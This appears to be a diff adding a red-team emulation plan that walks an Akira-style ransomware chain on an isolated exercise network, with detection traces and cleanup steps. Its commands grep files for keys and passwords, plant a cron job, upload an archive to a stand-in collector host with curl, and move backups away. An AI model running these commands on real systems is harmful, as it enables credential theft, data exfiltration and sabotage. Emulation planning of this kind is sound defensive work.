@@ -1,0 +1,127 @@
+# Emulation plan "Copper Gull", version 1.0
+# Corvane Logistics, on the exercise network only.
+# Behavior from MITRE ATT&CK group G1024 (Akira) and CISA AA24-109A.
+name: Copper Gull 1.0
+question: Could a ransomware gang stop the warehouses?
+group: G1024
+advisory: CISA AA24-109A
+where: the exercise network 10.10.94.0/24, and nowhere else
+when: Wednesday 2 June 2027, 09:00 to 16:00
+control: [Daniel Okafor, Marta Lindqvist]
+stop_word: LIGHTHOUSE
+never: [real data leaves, a file is destroyed,
+  another network is touched]
+entry:
+  id: E0
+  name: Log in with the supplier's password
+  technique: T1078
+  tactic: initial-access
+  why: The gang buys or guesses passwords for remote access without MFA
+  sample: "jump01 sshd-session: Accepted password for tidewell from
+    10.10.94.99 port 50000 ssh2"
+steps:
+- id: E1
+  name: See who works here
+  technique: T1087.001
+  tactic: discovery
+  why: Looks for accounts worth stealing
+  run: |
+    getent passwd | awk -F: '$3 >= 1000 {print $1, $5}'
+  trace: "jump01 exec: tidewell: getent passwd"
+  sample: "jump01 exec: tidewell: getent passwd"
+  source: ours
+- id: E2
+  name: Find other servers
+  technique: T1018
+  tactic: discovery
+  why: The gang scans for servers from its first machine
+  run: |
+    for h in file01 bkp01 wms01; do getent hosts $h; done
+  trace: "jump01 exec: tidewell: getent hosts"
+  sample: "jump01 exec: tidewell: getent hosts file01"
+- id: E3
+  name: Look for keys and passwords in files
+  technique: T1552.001
+  tactic: credential-access
+  why: Compromised accounts are how the gang moves on
+  run: grep -rlsE "PRIVATE KEY|password=" /opt /srv
+  trace: "jump01 exec: tidewell: grep"
+  sample: "jump01 exec: tidewell: grep -rlsE PRIVATE KEY|password=
+    /opt /srv"
+- id: E4
+  name: Log in to the file server with the key
+  technique: T1021.004
+  tactic: lateral-movement
+  why: The gang moves with real logins (RDP and SSH)
+  run: ssh $K svc-copy@file01 'id -un; ls /srv/share'
+  trace: "file01 sshd.*Accepted publickey for svc-copy from 10.10.94.5 "
+  sample: "file01 sshd-session: Accepted publickey for svc-copy from
+    10.10.94.5 port 50000 ssh2"
+  source: advisory
+- id: E5
+  name: Stay on the backup server with a cron job
+  technique: T1053.003
+  tactic: persistence
+  why: Stands in for the remote tools the gang installs
+  run: |
+    ssh $K svc-copy@bkp01 'echo "*/5 * * * * logger exercise-CG" |
+      crontab - && crontab -l'
+  clean: ssh $K svc-copy@bkp01 'crontab -r'
+  trace: "bkp01 crontab.*svc-copy"
+  sample: "bkp01 crontab: (svc-copy) REPLACE (svc-copy)"
+  source: ours
+- id: E6
+  name: Pack the dispatch folder
+  technique: T1560.001
+  tactic: collection
+  why: The gang packs data with WinRAR before it leaves
+  run: |
+    ssh $K svc-copy@file01 'tar -czf /tmp/cg.tgz -C /srv/share \
+      dispatch &&
+      ls -s /tmp/cg.tgz'
+  clean: ssh $K svc-copy@file01 'rm -f /tmp/cg.tgz'
+  trace: "file01 exec: svc-copy: tar"
+  sample: "file01 exec: svc-copy: tar -czf /tmp/cg.tgz -C /srv/share
+    dispatch"
+- id: E7
+  name: Send the package out
+  technique: T1048.003
+  tactic: exfiltration
+  why: Double extortion. Our server keeps only name and size
+  run: |
+    ssh $K svc-copy@file01 'curl -sf -T /tmp/cg.tgz \
+      http://files.collector.example/cg.tgz && echo sent'
+  trace: "file01 exec: svc-copy: curl"
+  sample: "file01 exec: svc-copy: curl -sf -T /tmp/cg.tgz
+    http://files.collector.example/cg.tgz"
+  source: ours
+- id: E8
+  name: Take the backups away
+  technique: T1490
+  tactic: impact
+  why: Without backups, the victim pays. We only move them
+  run: |
+    ssh $K svc-copy@bkp01 'mkdir -p hold &&
+      mv /srv/backups/file01/* hold/ &&
+      ls hold | wc -l'
+  clean: |
+    ssh $K svc-copy@bkp01 'mv hold/* /srv/backups/file01/; rmdir hold'
+  trace: "bkp01 files: renamed"
+  sample: "bkp01 files: renamed
+    /srv/backups/file01/dispatch-2027-06-01.tgz"
+  lines: 3
+  source: advisory
+- id: E9
+  name: Make the pick lists unusable
+  technique: T1486
+  tactic: impact
+  why: Stands in for encryption. We only rename the files
+  run: |
+    ssh $K svc-copy@file01 'cd /srv/share/dispatch &&
+      for f in picklist-*.csv; do mv $f $f.exercise; done; ls | wc -l'
+  clean: |
+    ssh $K svc-copy@file01 'cd /srv/share/dispatch &&
+      for f in *.exercise; do mv $f ${f%.exercise}; done'
+  trace: "file01 files: renamed"
+  sample: "file01 files: renamed /srv/share/dispatch/picklist-01.csv"
+  lines: 40
